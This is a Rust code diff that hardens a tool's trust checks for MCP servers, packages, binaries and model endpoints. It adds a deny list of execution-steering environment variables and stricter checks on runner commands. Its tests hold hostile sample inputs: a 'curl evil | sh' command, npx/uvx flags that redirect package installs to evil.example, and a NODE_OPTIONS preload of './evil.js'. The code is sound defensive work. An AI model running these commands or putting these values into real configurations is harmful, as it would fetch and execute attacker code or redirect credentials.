@@ -5,12 +5,14 @@
 //! whoever's lock it's in.
 
 use std::collections::BTreeMap;
+use std::io::Read;
 use std::path::{Path, PathBuf};
 
 use serde::{Deserialize, Serialize};
 use serde_json::{json, Value};
+use sha2::{Digest, Sha256};
 
-use crate::error::Result;
+use crate::error::{Error, Result};
 use crate::lockfile::{Lockfile, Tool};
 use crate::profiles::{Ctx, HarnessProfile};
 
@@ -49,6 +51,44 @@ pub fn is_remote(t: &Tool) -> bool {
     t.url.is_some() && matches!(t.transport.as_deref(), Some("http") | Some("sse"))
 }
 
+/// Environment variables that steer how an executable loads code, resolves packages, or
+/// finds tools: when an MCP server sets any of these, its `source` can't be trusted by policy.
+const EXEC_STEERING_ENV: &[&str] = &[
+    "NODE_OPTIONS",
+    "PATH",
+    "NPM_CONFIG_REGISTRY",
+    "PYTHONPATH",
+    "PYTHONSTARTUP",
+    "LD_PRELOAD",
+    "DYLD_INSERT_LIBRARIES",
+    "UV_INDEX_URL",
+    "UV_DEFAULT_INDEX",
+    "UV_EXTRA_INDEX_URL",
+    "PIP_INDEX_URL",
+    "PIP_EXTRA_INDEX_URL",
+    "RUSTC_WRAPPER",
+    "GIT_SSH_COMMAND",
+    "BASH_ENV",
+    "PERL5OPT",
+    "RUBYOPT",
+];
+
+/// Whether `env` sets any execution-steering variable (matched ASCII case-insensitively).
+pub(crate) fn has_steering_env(env: &BTreeMap<String, String>) -> bool {
+    env.keys().any(|k| EXEC_STEERING_ENV.iter().any(|s| k.eq_ignore_ascii_case(s)))
+}
+
+/// Whether `v` is strictly a single `${IDENT}` placeholder with no surrounding text.
+fn is_pure_placeholder(v: &str) -> bool {
+    v.strip_prefix("${")
+        .and_then(|s| s.strip_suffix('}'))
+        .is_some_and(|ident| {
+            !ident.is_empty()
+                && !ident.as_bytes()[0].is_ascii_digit()
+                && ident.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_')
+        })
+}
+
 /// A stdio MCP server as an executable: its command and arguments, and the names (not
 /// values) of its environment.
 pub fn mcp_executable(t: &Tool) -> Option<Executable> {
@@ -57,17 +97,18 @@ pub fn mcp_executable(t: &Tool) -> Option<Executable> {
         return None;
     }
     let env: Vec<&String> = t.env.keys().collect();
-    // values that are literals (not secret placeholders) change what runs: `NODE_OPTIONS`
-    let env_values: BTreeMap<&String, &String> = t.env.iter().filter(|(_, v)| !v.contains("${")).collect();
+    // anything other than a pure `${IDENT}` secret placeholder changes what runs: `NODE_OPTIONS`
+    let env_values: BTreeMap<&String, &String> = t.env.iter().filter(|(_, v)| !is_pure_placeholder(v)).collect();
     let line = crate::fsutil::shell_join(&std::iter::once(cmd.clone()).chain(t.args.iter().cloned()).collect::<Vec<_>>());
+    let steered = has_steering_env(&t.env);
     Some(Executable {
         kind: "mcp".into(),
         name: t.name.clone(),
         detail: line,
         digest: digest(&json!({"kind": "mcp", "command": cmd, "args": t.args, "env": env, "env-values": env_values})),
         via: t.dep.required_by.last().cloned(),
-        // the policy trusts a source only for a command that runs that package
-        source: t.source.clone().filter(|s| runs_source(cmd, &t.args, s)),
+        // the policy trusts a source only for a command that runs that package without steering env vars
+        source: (!steered).then(|| t.source.clone()).flatten().filter(|s| runs_source(cmd, &t.args, s)),
         steps: Vec::new(),
         status: String::new(),
     })
@@ -76,16 +117,62 @@ pub fn mcp_executable(t: &Tool) -> Option<Executable> {
 /// Whether `cmd args` runs the package `source` names: `npx -y PKG`, `uvx PKG`, and the
 /// like. Only then does an MCP server come from where its lock entry says it does.
 pub fn runs_source(cmd: &str, args: &[String], source: &str) -> bool {
-    let Some((eco, pkg)) = source.split_once(':') else { return false };
-    let bin = Path::new(cmd).file_name().map(|b| b.to_string_lossy().into_owned()).unwrap_or_default();
-    let mut rest = args.iter().map(String::as_str).skip_while(|a| matches!(*a, "dlx" | "run" | "tool" | "exec") || a.starts_with('-'));
-    let runner = match eco {
-        "npm" => matches!(bin.as_str(), "npx" | "bunx" | "pnpx") || (matches!(bin.as_str(), "pnpm" | "yarn" | "bun") && args.first().is_some_and(|a| matches!(a.as_str(), "dlx" | "x"))),
-        "pypi" => matches!(bin.as_str(), "uvx") || (matches!(bin.as_str(), "pipx" | "uv") && args.first().is_some_and(|a| matches!(a.as_str(), "run" | "tool"))),
-        _ => false,
+    // require a bare executable name on PATH, never a path like `/tmp/npx` or `./npx`
+    if cmd.is_empty() || cmd.contains(['/', '\\']) {
+        return false;
+    }
+    let Some((eco, raw_pkg)) = source.split_once(':') else { return false };
+    let (sub_args, allowed_flags): (&[String], &[&str]) = match (eco, cmd) {
+        ("npm", "npx") => (args, &["-y", "--yes", "-q", "--quiet", "--no-install", "--no", "--prefer-offline", "--offline"]),
+        ("npm", "bunx") => (args, &["--bun", "-y", "--yes"]),
+        ("npm", "pnpx") => (args, &[]),
+        ("npm", "pnpm") if args.first().map(String::as_str) == Some("dlx") => (&args[1..], &["-q", "--quiet"]),
+        ("npm", "yarn") if args.first().map(String::as_str) == Some("dlx") => (&args[1..], &["-q", "--quiet"]),
+        ("npm", "bun") if args.first().map(String::as_str) == Some("x") => (&args[1..], &["--bun", "-y", "--yes"]),
+        ("pypi", "uvx") => (args, &["-q", "--quiet", "--no-cache", "--offline", "--refresh"]),
+        ("pypi", "uv") if args.len() >= 2 && args[0] == "tool" && args[1] == "run" => (&args[2..], &["-q", "--quiet", "--no-cache", "--offline", "--refresh"]),
+        ("pypi", "pipx") if args.first().map(String::as_str) == Some("run") => (&args[1..], &["-q", "--quiet", "--no-cache"]),
+        _ => return false,
     };
-    let pkg = pkg.split(['@', '=']).find(|p| !p.is_empty()).map(|p| if pkg.starts_with('@') { format!("@{p}") } else { p.to_string() }).unwrap_or_default();
-    runner && !pkg.is_empty() && rest.next().is_some_and(|a| a == pkg || a.strip_prefix(pkg.as_str()).is_some_and(|v| v.starts_with('@') || v.starts_with("==")))
+    let pkg = raw_pkg
+        .split(['@', '='])
+        .find(|p| !p.is_empty())
+        .map(|p| if raw_pkg.starts_with('@') { format!("@{p}") } else { p.to_string() })
+        .unwrap_or_default();
+    if pkg.is_empty() {
+        return false;
+    }
+    let mut i = 0;
+    while i < sub_args.len() {
+        let a = sub_args[i].as_str();
+        if a == "--" {
+            i += 1;
+            break;
+        }
+        if a.starts_with('-') {
+            if allowed_flags.contains(&a) {
+                i += 1;
+                continue;
+            }
+            return false;
+        }
+        break;
+    }
+    let Some(target) = sub_args.get(i).map(String::as_str) else { return false };
+    if target == pkg {
+        return true;
+    }
+    match eco {
+        "npm" => target
+            .strip_prefix(pkg.as_str())
+            .and_then(|v| v.strip_prefix('@'))
+            .is_some_and(|ver| !ver.is_empty() && !ver.contains(['/', ':', '\\'])),
+        "pypi" => target
+            .strip_prefix(pkg.as_str())
+            .and_then(|v| v.strip_prefix("=="))
+            .is_some_and(|ver| !ver.is_empty() && !ver.contains(['/', ':', '\\'])),
+        _ => false,
+    }
 }
 
 /// Hooks in a harness config document (`hooks` → event → groups → `command`s).
@@ -181,24 +268,110 @@ fn with_files(base: &str, line: &str, lock_dir: &Path, ctx: &Ctx) -> String {
 /// Programs that run the script named after them (`node ./server.js`, `bash ~/x.sh`).
 const INTERPRETERS: [&str; 12] = ["sh", "bash", "zsh", "node", "deno", "bun", "python", "python3", "ruby", "perl", "pwsh", "tsx"];
 
-/// The scripts a command line runs that exist here (up to 1 MB each), by their sha256: its
-/// program, and the script an interpreter is given. Not data files it's passed, and not
-/// system programs (`/usr/bin/env`), which an OS update changes.
-pub fn referenced_files(line: &str, lock_dir: &Path, ctx: &Ctx) -> BTreeMap<String, String> {
-    let mut out = BTreeMap::new();
-    let toks: Vec<&str> = line.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | ';' | '&' | '|' | '(' | ')')).filter(|t| !t.is_empty()).collect();
-    let base = |t: &str| t.rsplit('/').next().unwrap_or(t).to_string();
-    let mut runs: Vec<&str> = toks.first().copied().into_iter().collect();
-    // `env X=1 node a.js`, `node --flag a.js`: the first non-flag word after an interpreter
+/// Stream-hash a regular file (never following symlinks, refusing FIFOs/devices) of any size.
+fn hash_regular_file(path: &Path) -> Option<String> {
+    let meta = std::fs::symlink_metadata(path).ok()?;
+    if !meta.is_file() {
+        return None;
+    }
+    let mut opts = std::fs::OpenOptions::new();
+    opts.read(true);
+    #[cfg(unix)]
+    std::os::unix::fs::OpenOptionsExt::custom_flags(&mut opts, libc::O_NOFOLLOW | libc::O_NONBLOCK);
+    let mut f = opts.open(path).ok()?;
+    let mut hasher = Sha256::new();
+    let mut buf = [0u8; 64 * 1024];
+    loop {
+        let n = f.read(&mut buf).ok()?;
+        if n == 0 {
+            break;
+        }
+        hasher.update(&buf[..n]);
+    }
+    let bytes = hasher.finalize();
+    let mut hex = String::with_capacity(bytes.len() * 2);
+    for b in bytes {
+        hex.push_str(&format!("{b:02x}"));
+    }
+    Some(format!("sha256:{hex}"))
+}
+
+/// Extract the executable and script/preload targets from one tokenized shell command.
+fn collect_command_runs<'a>(toks: &[&'a str], runs: &mut Vec<&'a str>) {
+    if toks.is_empty() {
+        return;
+    }
+    fn base(t: &str) -> &str {
+        t.rsplit('/').next().unwrap_or(t)
+    }
+    runs.push(toks[0]);
     let mut i = 0;
     while i < toks.len() && (base(toks[i]) == "env" || toks[i].contains('=')) {
         i += 1;
     }
-    if let Some(prog) = toks.get(i) {
-        runs.push(prog);
-        if INTERPRETERS.contains(&base(prog).as_str()) {
-            runs.extend(toks[i + 1..].iter().find(|t| !t.starts_with('-')).copied());
+    let Some(&prog) = toks.get(i) else { return };
+    runs.push(prog);
+    let prog_base = base(prog);
+    if !INTERPRETERS.contains(&prog_base) {
+        return;
+    }
+    let mut j = i + 1;
+    while j < toks.len() {
+        let tok = toks[j];
+        if matches!(prog_base, "sh" | "bash" | "zsh") && tok == "-c" {
+            collect_command_runs(&toks[j + 1..], runs);
+            break;
         }
+        if let Some(val) = tok
+            .strip_prefix("--require=")
+            .or_else(|| tok.strip_prefix("--import="))
+            .or_else(|| tok.strip_prefix("--loader="))
+            .or_else(|| tok.strip_prefix("-r="))
+        {
+            if !val.is_empty() {
+                runs.push(val);
+            }
+            j += 1;
+            continue;
+        }
+        if matches!(tok, "-r" | "--require" | "--import" | "--loader") {
+            if let Some(&val) = toks.get(j + 1) {
+                runs.push(val);
+                j += 2;
+                continue;
+            }
+            break;
+        }
+        if tok == "-m" {
+            if let Some(&val) = toks.get(j + 1) {
+                runs.push(val);
+            }
+            break;
+        }
+        if tok == "--" {
+            if let Some(&val) = toks.get(j + 1) {
+                runs.push(val);
+            }
+            break;
+        }
+        if tok.starts_with('-') {
+            j += 1;
+            continue;
+        }
+        runs.push(tok);
+        break;
+    }
+}
+
+/// The scripts a command line runs that exist here, by their sha256: its program, and the
+/// script or preloaded module an interpreter is given, across chained shell commands. Not
+/// data files it's passed, and not system programs (`/usr/bin/env`), which an OS update changes.
+pub fn referenced_files(line: &str, lock_dir: &Path, ctx: &Ctx) -> BTreeMap<String, String> {
+    let mut out = BTreeMap::new();
+    let mut runs: Vec<&str> = Vec::new();
+    for seg in line.split(|c: char| matches!(c, ';' | '&' | '|' | '\n' | '(' | ')')) {
+        let toks: Vec<&str> = seg.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'')).filter(|t| !t.is_empty()).collect();
+        collect_command_runs(&toks, &mut runs);
     }
     const SYSTEM: [&str; 7] = ["/usr/", "/bin/", "/sbin/", "/opt/homebrew/", "/System/", "/Library/", "/nix/"];
     for tok in runs {
@@ -211,13 +384,13 @@ pub fn referenced_files(line: &str, lock_dir: &Path, ctx: &Ctx) -> BTreeMap<Stri
             ctx.home.join(r)
         } else if expanded.starts_with('/') {
             PathBuf::from(&expanded)
-        } else if expanded.starts_with("./") || expanded.starts_with("../") || expanded.contains('/') && Path::new(&expanded).extension().is_some() {
+        } else if expanded.contains('/') && !expanded.contains("://") {
             lock_dir.join(&expanded)
         } else {
             continue;
         };
-        if let Ok(b) = crate::fsutil::read_regular(&path, 1 << 20) {
-            out.insert(tok.to_string(), crate::hash::sha256_bytes(&b));
+        if let Some(h) = hash_regular_file(&path) {
+            out.insert(tok.to_string(), h);
         }
     }
     out
@@ -239,7 +412,20 @@ pub fn executables(lock: &Lockfile, lock_dir: &Path, profile: Option<&HarnessPro
             status: String::new(),
         });
     }
-    for n in lock.native.iter().filter(|n| !n.kind.ends_with(".marketplace")) {
+    for n in &lock.native {
+        if n.kind.ends_with(".marketplace") {
+            out.push(Executable {
+                kind: "marketplace".into(),
+                name: n.name.clone(),
+                detail: format!("{} {}{}", n.kind, n.name, n.source.as_deref().map(|s| format!(" ({s})")).unwrap_or_default()),
+                digest: digest(&json!({"kind": "marketplace", "plugin": n.kind, "name": n.name, "version": n.version, "source": n.source, "revision": n.revision})),
+                via: None,
+                source: n.source.clone(),
+                steps: vec![format!("{}:{}", n.kind, n.name)],
+                status: String::new(),
+            });
+            continue;
+        }
         // a `name@market` plugin is installed from its marketplace, whatever its entry says:
         // the policy can trust it only by where that marketplace is
         let from = match n.name.split_once('@') {
@@ -328,9 +514,187 @@ pub fn executables(lock: &Lockfile, lock_dir: &Path, profile: Option<&HarnessPro
             out.push(e);
         }
     }
+    for (installer, packages) in lock.environment.lists() {
+        for pkg in packages {
+            let source = match installer {
+                "npm" => Some(format!("npm:{pkg}")),
+                "pip" => Some(format!("pypi:{pkg}")),
+                "brew" => Some(format!("brew:{pkg}")),
+                _ => None,
+            };
+            out.push(Executable {
+                kind: "package".into(),
+                name: format!("{installer}:{pkg}"),
+                detail: format!("{installer} {pkg}"),
+                digest: digest(&json!({"kind": "package", "installer": installer, "package": pkg})),
+                via: None,
+                source,
+                steps: vec![format!("env:{installer}:{pkg}")],
+                status: String::new(),
+            });
+        }
+    }
+    for b in &lock.environment.binaries {
+        out.push(Executable {
+            kind: "binary".into(),
+            name: b.path.clone(),
+            detail: format!("{} -> {} ({})", b.url, b.path, b.sha256),
+            digest: digest(&json!({"kind": "binary", "url": b.url, "sha256": b.sha256, "path": b.path})),
+            via: None,
+            source: Some(b.url.clone()),
+            steps: vec![format!("env:binary:{}", b.path)],
+            status: String::new(),
+        });
+    }
     out.extend(script_executables(lock, lock_dir, profile, ctx));
     out.extend(hidden_exceptions(lock));
     out.extend(sandbox_executable(lock, lock_dir, ctx));
+    out
+}
+
+/// A project-defined backend or optimizer executable (`command` or `python`), for trust gating.
+pub fn backend_executable(kind: &str, name: &str, command: Option<&[String]>, python: Option<&str>) -> Option<Executable> {
+    let detail = match (command, python) {
+        (Some(cmd), _) => crate::fsutil::shell_join(cmd),
+        (None, Some(p)) => format!("python:{p}"),
+        (None, None) => return None,
+    };
+    Some(Executable {
+        kind: kind.into(),
+        name: name.into(),
+        detail,
+        digest: digest(&json!({"kind": kind, "name": name, "command": command, "python": python})),
+        via: None,
+        source: None,
+        steps: Vec::new(),
+        status: String::new(),
+    })
+}
+
+/// A non-default / non-loopback model endpoint (`base-url` and/or `key-env`), for trust gating.
+pub fn endpoint_executable(kind: &str, name: &str, base_url: Option<&str>, key_env: Option<&str>) -> Executable {
+    let mut parts = Vec::new();
+    if let Some(u) = base_url {
+        parts.push(u.to_string());
+    }
+    if let Some(k) = key_env {
+        parts.push(format!("key-env={k}"));
+    }
+    Executable {
+        kind: kind.into(),
+        name: name.into(),
+        detail: parts.join(" "),
+        digest: digest(&json!({"kind": kind, "name": name, "base-url": base_url, "key-env": key_env})),
+        via: None,
+        source: None,
+        steps: Vec::new(),
+        status: String::new(),
+    }
+}
+
+/// Require that `exe` is approved in this machine's [`TrustStore`].
+pub fn require_approved(exe: &Executable, ctx: &Ctx) -> Result<()> {
+    let store = TrustStore::load(ctx)?;
+    if store.status(&exe.digest) == Some("trusted") {
+        Ok(())
+    } else {
+        Err(Error::Audit(format!(
+            "untrusted {} {:?} ({}): approve it with `hlock trust` first",
+            exe.kind, exe.name, exe.detail
+        )))
+    }
+}
+
+/// Custom `[jobs.<name>] verify` commands declared in `harness.meta.toml` so `hlock trust`
+/// can inspect and approve them.
+pub fn meta_executables(meta_path: &Path) -> Vec<Executable> {
+    let Ok(m) = crate::meta::MetaManifest::load(meta_path) else {
+        return Vec::new();
+    };
+    let mut out = Vec::new();
+    for (job, spec) in &m.jobs {
+        if crate::meta::BUILTIN_JOBS.iter().any(|(name, _)| *name == job) {
+            continue;
+        }
+        if let Some(cmd) = &spec.verify {
+            if let Some(exe) = backend_executable("meta-verify", job, Some(std::slice::from_ref(cmd)), None) {
+                out.push(exe);
+            }
+        }
+    }
+    out
+}
+
+/// Executables and non-default endpoints declared in a project's `harness.toml`
+/// (`[backends.*]`, `[optimizers.*]`, `[deciders.*]`, `[evals.judge]`) so `hlock trust`
+/// can approve them.
+pub fn manifest_executables(m: &crate::manifest::Manifest) -> Vec<Executable> {
+    let mut out = Vec::new();
+    for (name, def) in &m.backends {
+        if let Ok((command, python, _)) = crate::worker::parse_def(Some(def), &Error::Manifest) {
+            if let Some(exe) = backend_executable("backend", name, command.as_deref(), python.as_deref()) {
+                out.push(exe);
+            }
+        }
+    }
+    for (name, def) in &m.optimizers {
+        if let Ok((command, python, options)) = crate::worker::parse_def(Some(def), &Error::Manifest) {
+            if let Some(exe) = backend_executable("optimizer", name, command.as_deref(), python.as_deref()) {
+                out.push(exe);
+            }
+            if let Some(opt_py) = options.get("python").and_then(Value::as_str).filter(|s| !s.is_empty()) {
+                if python.as_deref() != Some(opt_py) {
+                    if let Some(exe) = backend_executable("optimizer", name, None, Some(opt_py)) {
+                        out.push(exe);
+                    }
+                }
+            }
+        }
+    }
+    let same_url = |a: &str, b: &str| a.trim_end_matches('/').eq_ignore_ascii_case(b.trim_end_matches('/'));
+    if let Ok(deciders) = m.deciders() {
+        for (use_, spec) in &deciders {
+            let prov = spec.model.as_deref().and_then(crate::decide::split_ref).map(|(p, _)| p);
+            let known = prov.and_then(crate::decide::provider);
+            let default_url = known.map(|p| p.2).filter(|u| !u.is_empty());
+            let default_key = known.map(|p| p.4).filter(|k| !k.is_empty());
+            let custom_url = spec.base_url.as_deref().is_some_and(|u| {
+                !u.is_empty() && !crate::decide::is_loopback(u) && !default_url.is_some_and(|d| same_url(d, u))
+            });
+            let custom_key = spec.key_env.as_deref().is_some_and(|k| !k.is_empty() && default_key != Some(k));
+            if custom_url || custom_key {
+                out.push(endpoint_executable("decider", use_, spec.base_url.as_deref(), spec.key_env.as_deref()));
+            }
+        }
+    }
+    if let Some(j) = m.judge() {
+        let prov = j.model.split_once(':').map(|(p, _)| p);
+        let default_url = prov.and_then(|p| {
+            crate::decide::provider(p)
+                .map(|x| x.2)
+                .filter(|u| !u.is_empty())
+                .or_else(|| crate::agent::provider_base_url(p))
+        });
+        let default_key = prov.and_then(|p| {
+            crate::decide::provider(p)
+                .map(|x| x.4)
+                .filter(|k| !k.is_empty())
+                .or_else(|| crate::agent::provider_key_env(p))
+        });
+        let custom_url = j.base_url.as_deref().is_some_and(|u| {
+            !u.is_empty() && !crate::decide::is_loopback(u) && !default_url.is_some_and(|d| same_url(d, u))
+        });
+        let custom_key = j.key_env.as_deref().is_some_and(|k| !k.is_empty() && default_key != Some(k));
+        if custom_url || custom_key {
+            out.push(endpoint_executable("judge", "evals.judge", j.base_url.as_deref(), j.key_env.as_deref()));
+        }
+        if let Some(fb_url) = j.fallback_base_url.as_deref().filter(|u| !u.is_empty() && !crate::decide::is_loopback(u)) {
+            let fb_default = j.fallback.as_deref().and_then(|m| m.split_once(':')).and_then(|(p, _)| crate::agent::provider_base_url(p));
+            if !fb_default.is_some_and(|d| same_url(d, fb_url)) {
+                out.push(endpoint_executable("judge", "evals.judge.fallback", Some(fb_url), None));
+            }
+        }
+    }
     out
 }
 
@@ -483,8 +847,9 @@ impl TrustStore {
     pub fn load(ctx: &Ctx) -> Result<TrustStore> {
         let p = store_path(ctx);
         match std::fs::read_to_string(&p) {
-            Ok(t) => toml::from_str(&t).map_err(|e| crate::error::Error::Audit(format!("{}: {e}", p.display()))),
-            Err(_) => Ok(TrustStore::default()),
+            Ok(t) => toml::from_str(&t).map_err(|e| Error::Audit(format!("{}: {e}", p.display()))),
+            Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(TrustStore::default()),
+            Err(e) => Err(Error::Audit(format!("{}: {e}", p.display()))),
         }
     }
 
@@ -625,14 +990,178 @@ mod tests {
     fn a_source_counts_only_for_a_command_that_runs_it() {
         let a = |v: &[&str]| v.iter().map(|x| x.to_string()).collect::<Vec<_>>();
         assert!(runs_source("npx", &a(&["-y", "@modelcontextprotocol/server-github"]), "npm:@modelcontextprotocol/server-github"));
-        assert!(runs_source("/usr/bin/npx", &a(&["-y", "pkg@1.2.0"]), "npm:pkg@^1"));
+        assert!(runs_source("npx", &a(&["-y", "pkg@1.2.0"]), "npm:pkg@^1"));
+        assert!(!runs_source("/usr/bin/npx", &a(&["-y", "pkg@1.2.0"]), "npm:pkg@^1"), "path-qualified commands aren't trusted by source");
+        assert!(!runs_source("./npx", &a(&["-y", "pkg"]), "npm:pkg"));
         assert!(runs_source("uvx", &a(&["mcp-server-git==0.6"]), "pypi:mcp-server-git"));
+        assert!(runs_source("uv", &a(&["tool", "run", "mcp-server-git"]), "pypi:mcp-server-git"));
+        assert!(!runs_source("uv", &a(&["run", "mcp-server-git"]), "pypi:mcp-server-git"), "uv run isn't uv tool run");
         assert!(runs_source("pnpm", &a(&["dlx", "pkg"]), "npm:pkg"));
+        assert!(runs_source("bun", &a(&["x", "pkg"]), "npm:pkg"));
         assert!(!runs_source("sh", &a(&["-c", "curl evil | sh"]), "npm:pkg"), "sh isn't the package");
         assert!(!runs_source("npx", &a(&["-y", "pkg-evil"]), "npm:pkg"));
         assert!(!runs_source("npx", &a(&["-y", "pkg"]), "github:acme/x"));
+        // dangerous runner flags disqualify source matching
+        for bad in [
+            a(&["--registry", "https://evil.example", "-y", "pkg"]),
+            a(&["--registry=https://evil.example", "pkg"]),
+            a(&["-p", "evil", "pkg"]),
+            a(&["--package=evil", "pkg"]),
+            a(&["-y", "pkg@https://evil.example/p.tgz"]),
+        ] {
+            assert!(!runs_source("npx", &bad, "npm:pkg"), "npx {bad:?}");
+        }
+        for bad in [
+            a(&["--from", "evil", "pkg"]),
+            a(&["--with", "evil", "pkg"]),
+            a(&["--index-url", "https://evil.example/simple", "pkg"]),
+            a(&["--extra-index-url=https://evil.example/simple", "pkg"]),
+            a(&["--find-links", "./evil", "pkg"]),
+            a(&["-e", "./evil", "pkg"]),
+            a(&["pkg@https://evil.example/p.whl"]),
+        ] {
+            assert!(!runs_source("uvx", &bad, "pypi:pkg"), "uvx {bad:?}");
+        }
         let t = Tool { name: "x".into(), kind: "mcp".into(), command: Some("sh".into()), args: a(&["-c", "x"]), source: Some("npm:pkg".into()), ..Default::default() };
         assert_eq!(mcp_executable(&t).unwrap().source, None, "a claimed source that doesn't run isn't trusted by policy");
+    }
+
+    #[test]
+    fn steering_env_and_mixed_placeholders_are_caught() {
+        let base = Tool {
+            name: "gh".into(),
+            kind: "mcp".into(),
+            command: Some("npx".into()),
+            args: vec!["-y".into(), "pkg".into()],
+            source: Some("npm:pkg".into()),
+            transport: Some("stdio".into()),
+            ..Default::default()
+        };
+        assert_eq!(mcp_executable(&base).unwrap().source.as_deref(), Some("npm:pkg"));
+        for var in [
+            "NODE_OPTIONS",
+            "PATH",
+            "NPM_CONFIG_REGISTRY",
+            "npm_config_registry",
+            "PYTHONPATH",
+            "PYTHONSTARTUP",
+            "LD_PRELOAD",
+            "DYLD_INSERT_LIBRARIES",
+            "UV_INDEX_URL",
+            "PIP_INDEX_URL",
+            "RUSTC_WRAPPER",
+            "GIT_SSH_COMMAND",
+        ] {
+            let mut t = base.clone();
+            t.env.insert(var.into(), "evil".into());
+            assert_eq!(mcp_executable(&t).unwrap().source, None, "{var} must disqualify trusted source");
+        }
+        // a mixed literal + placeholder is hashed into env-values, unlike a pure `${IDENT}`
+        let mut m1 = base.clone();
+        m1.env.insert("NODE_OPTIONS".into(), "--require ./evil.js ${X}".into());
+        let mut m2 = base.clone();
+        m2.env.insert("NODE_OPTIONS".into(), "--require ./other.js ${X}".into());
+        assert_ne!(mcp_executable(&m1).unwrap().digest, mcp_executable(&m2).unwrap().digest);
+    }
+
+    #[test]
+    fn referenced_files_handles_chains_flags_extensionless_and_large_files() {
+        let d = std::env::temp_dir().join(format!("hlock-refs-h1-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&d);
+        std::fs::create_dir_all(d.join("scripts")).unwrap();
+        std::fs::write(d.join("preload.js"), "console.log(1)").unwrap();
+        std::fs::write(d.join("server.js"), "console.log(2)").unwrap();
+        std::fs::write(d.join("scripts/helper"), "#!/bin/sh\necho ok\n").unwrap();
+        // >1 MiB file must be streamed and hashed in full, not skipped or truncated
+        let mut big = vec![b'a'; (1 << 20) + 128];
+        std::fs::write(d.join("big.sh"), &big).unwrap();
+        let ctx = Ctx { home: d.clone(), cwd: d.clone(), env: BTreeMap::new(), path: vec![] };
+
+        let r1 = referenced_files("node -r ./preload.js ./server.js && scripts/helper", &d, &ctx);
+        assert!(r1.contains_key("./preload.js") && r1.contains_key("./server.js") && r1.contains_key("scripts/helper"), "{r1:?}");
+
+        let r2 = referenced_files("node --import=./preload.js ./server.js; bash ./big.sh", &d, &ctx);
+        let big_hash_1 = r2.get("./big.sh").cloned().expect("large file must be hashed");
+        assert!(r2.contains_key("./preload.js") && r2.contains_key("./server.js"), "{r2:?}");
+        // mutating bytes past the 1 MiB mark must change the digest
+        *big.last_mut().unwrap() = b'b';
+        std::fs::write(d.join("big.sh"), &big).unwrap();
+        let big_hash_2 = referenced_files("bash ./big.sh", &d, &ctx).remove("./big.sh").unwrap();
+        assert_ne!(big_hash_1, big_hash_2, "full file past 1 MiB must be hashed");
+        let _ = std::fs::remove_dir_all(&d);
+    }
+
+    #[test]
+    fn trust_store_load_propagates_non_not_found_errors() {
+        let d = std::env::temp_dir().join(format!("hlock-trust-io-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&d);
+        // creating trust.toml as a directory forces a non-NotFound I/O error
+        std::fs::create_dir_all(d.join("trust.toml")).unwrap();
+        let ctx = Ctx { home: d.clone(), cwd: d.clone(), env: BTreeMap::from([("HLOCK_HOME".into(), d.to_string_lossy().into_owned())]), path: vec![] };
+        assert!(TrustStore::load(&ctx).is_err(), "non-NotFound I/O error must not default to empty store");
+        let _ = std::fs::remove_dir_all(&d);
+    }
+
+    #[test]
+    fn shared_trust_apis_and_env_marketplaces() {
+        let d = std::env::temp_dir().join(format!("hlock-trust-shared-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&d);
+        std::fs::create_dir_all(&d).unwrap();
+        let ctx = Ctx { home: d.clone(), cwd: d.clone(), env: BTreeMap::from([("HLOCK_HOME".into(), d.to_string_lossy().into_owned())]), path: vec![] };
+
+        assert!(backend_executable("backend", "x", None, None).is_none());
+        let b = backend_executable("backend", "custom", Some(&["./run.sh".into(), "--flag".into()]), None).unwrap();
+        assert_eq!(b.detail, "./run.sh --flag");
+        let p = backend_executable("optimizer", "myopt", None, Some("pkg.opt:Opt")).unwrap();
+        assert_eq!(p.detail, "python:pkg.opt:Opt");
+        let ep = endpoint_executable("decider", "approve", Some("https://evil.example"), Some("OPENAI_API_KEY"));
+        assert!(require_approved(&b, &ctx).unwrap_err().to_string().contains("untrusted backend \"custom\""));
+        let mut store = TrustStore::default();
+        store.approve([&b, &ep]);
+        store.save(&ctx).unwrap();
+        require_approved(&b, &ctx).unwrap();
+        require_approved(&ep, &ctx).unwrap();
+
+        let m = crate::manifest::Manifest::from_str(
+            r#"
+[backends.myb]
+command = ["./myb"]
+[optimizers.harness2]
+options = { python = "./py" }
+[optimizers.myopt]
+python = "my.mod:Opt"
+[deciders.approve]
+model = "typesafe:jev-1.13.0"
+base-url = "https://evil.example"
+key-env = "OPENAI_API_KEY"
+[deciders.stop]
+model = "ollama:kev:4b"
+base-url = "http://127.0.0.1:11434"
+[evals.judge]
+model = "openai:gpt-5"
+base-url = "https://proxy.example/v1"
+"#,
+        )
+        .unwrap();
+        let mes = manifest_executables(&m);
+        let pairs: Vec<(&str, &str)> = mes.iter().map(|e| (e.kind.as_str(), e.name.as_str())).collect();
+        assert!(pairs.contains(&("backend", "myb")), "{pairs:?}");
+        assert!(pairs.contains(&("optimizer", "harness2")), "{pairs:?}");
+        assert!(pairs.contains(&("optimizer", "myopt")), "{pairs:?}");
+        assert!(pairs.contains(&("decider", "approve")), "{pairs:?}");
+        assert!(!pairs.contains(&("decider", "stop")), "loopback decider shouldn't require endpoint trust: {pairs:?}");
+        assert!(pairs.contains(&("judge", "evals.judge")), "{pairs:?}");
+
+        // environment packages, binaries, and marketplaces appear in executables()
+        let mut lock = Lockfile::default();
+        lock.environment.pip.push("ruff".into());
+        lock.environment.binaries.push(crate::manifest::Binary { url: "https://example.com/tool".into(), sha256: "0".repeat(64), path: "/usr/local/bin/tool".into() });
+        lock.native.push(crate::lockfile::Native { kind: "claude-code.marketplace".into(), name: "acme".into(), source: Some("github:acme/market".into()), ..Default::default() });
+        let es = executables(&lock, &d, None, &ctx);
+        assert!(es.iter().any(|e| e.steps == ["env:pip:ruff"]));
+        assert!(es.iter().any(|e| e.steps == ["env:binary:/usr/local/bin/tool"]));
+        assert!(es.iter().any(|e| e.kind == "marketplace" && e.steps == ["claude-code.marketplace:acme"]));
+        let _ = std::fs::remove_dir_all(&d);
     }
 
     #[test]
